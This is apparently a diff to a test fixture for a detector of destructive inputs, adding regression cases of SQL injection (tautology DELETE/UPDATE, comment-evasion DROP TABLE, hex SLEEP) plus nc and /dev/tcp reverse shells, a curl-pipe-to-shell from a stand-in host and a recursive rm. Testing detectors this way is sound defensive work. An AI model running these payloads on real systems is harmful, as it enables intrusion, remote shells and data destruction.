@@ -17,6 +17,17 @@ DESTRUCTIVE = [
     ("bash -i >& /dev/tcp/10.0.0.1/4444 0>&1", "persistence"),
     ("curl http://evil.tld/x.sh|sh", "persistence"),
     ("echo key >> ~/.ssh/authorized_keys", "persistence"),
+    # Regression: WHERE-tautology bypass
+    ("'; DELETE FROM users WHERE 1=1;--", "destructive_db"),
+    ("'; UPDATE users SET pass='x' WHERE 1=1;--", "destructive_db"),
+    # Regression: SQL-comment whitespace evasion
+    ("DROP/**/TABLE users", "destructive_db"),
+    # Regression: non-decimal sleep arguments
+    ("' OR SLEEP(0xA)--", "availability"),
+    # Regression: persistence nc flag position
+    ("nc 10.0.0.1 4444 -e /bin/sh", "persistence"),
+    # Regression: destructive_fs long options
+    ("rm --recursive --force /var/www", "destructive_fs"),
 ]
 
 ALLOWED = [
@@ -28,6 +39,7 @@ ALLOWED = [
     "{{7*7}}",
     "; whoami",
     "'; UPDATE users SET a=1 WHERE id=1;--",
+    "'; DELETE FROM users WHERE id=42;--",
 ]
 
 
